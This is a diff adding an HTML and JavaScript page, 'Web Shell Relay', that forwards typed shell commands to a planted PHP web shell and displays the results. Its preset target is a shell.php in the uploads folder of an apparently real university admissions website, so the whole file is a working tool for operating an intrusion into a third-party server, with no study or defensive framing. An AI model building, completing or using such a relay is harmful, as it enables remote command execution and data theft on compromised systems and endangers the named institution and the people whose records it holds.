@@ -1,0 +1,90 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Web Shell Relay</title>
+<style>
+  body { font-family: monospace; background: #111; color: #0f0; padding: 20px; }
+  #output { background: #000; border: 1px solid #333; padding: 10px; height: 400px; overflow-y: auto; white-space: pre-wrap; margin-bottom: 10px; }
+  input { width: 70%; padding: 6px; font-family: monospace; font-size: 14px; margin-right: 5px; }
+  button { padding: 6px 12px; font-size: 14px; cursor: pointer; }
+  .prompt { color: #0ff; }
+  .err { color: #f55; }
+  .url-box { margin-bottom: 15px; background: #0a0a0a; border: 1px solid #333; padding: 10px; display: inline-block; }
+</style>
+</head>
+<body>
+<h2>Web Shell Relay</h2>
+
+<div class="url-box">
+  <label for="shellUrl">Shell URL:</label><br>
+  <input type="text" id="shellUrl" placeholder="https://target.com/path/shell.php?cmd=" value="https://universitysolutions.in/admission/uploads/shell.php?cmd=">
+  <button onclick="saveUrl()">Save URL</button>
+</div>
+
+<div id="output"></div>
+
+<div>
+  <span class="prompt">www-data@target:~$</span>
+  <input type="text" id="cmd" placeholder="Enter command (e.g. id, whoami, ls -la)">
+  <button onclick="run()">Run</button>
+  <button onclick="document.getElementById('output').innerHTML=''">Clear</button>
+  <button onclick="downloadLog()">Save Output</button>
+</div>
+
+<script>
+const urlInput = document.getElementById('shellUrl');
+const out = document.getElementById('output');
+const cmdInput = document.getElementById('cmd');
+
+function getUrl() {
+  return urlInput.value.trim();
+}
+
+function saveUrl() {
+  const u = getUrl();
+  if (!u) { log('Please enter a valid URL', 'err'); return; }
+  log('Shell URL set: ' + u);
+}
+
+function log(text, cls='') {
+  const div = document.createElement('div');
+  if (cls) div.className = cls;
+  div.textContent = text;
+  out.appendChild(div);
+  out.scrollTop = out.scrollHeight;
+}
+
+async function run() {
+  const baseUrl = getUrl();
+  const cmd = cmdInput.value.trim();
+  if (!baseUrl) { log('Please set a Shell URL first', 'err'); return; }
+  if (!cmd) return;
+
+  log('$ ' + cmd);
+  cmdInput.value = '';
+
+  try {
+    const fullUrl = baseUrl + encodeURIComponent(cmd);
+    const res = await fetch(fullUrl);
+    const text = await res.text();
+    if (text.trim() === '') log('(empty output)');
+    else log(text);
+  } catch (e) {
+    log('Error: ' + e.message, 'err');
+  }
+}
+
+function downloadLog() {
+  const blob = new Blob([out.innerText], {type: 'text/plain'});
+  const url = URL.createObjectURL(blob);
+  const a = document.createElement('a');
+  a.href = url;
+  a.download = 'shell_output.txt';
+  a.click();
+}
+
+cmdInput.addEventListener('keypress', e => { if (e.key === 'Enter') run(); });
+</script>
+</body>
+</html>
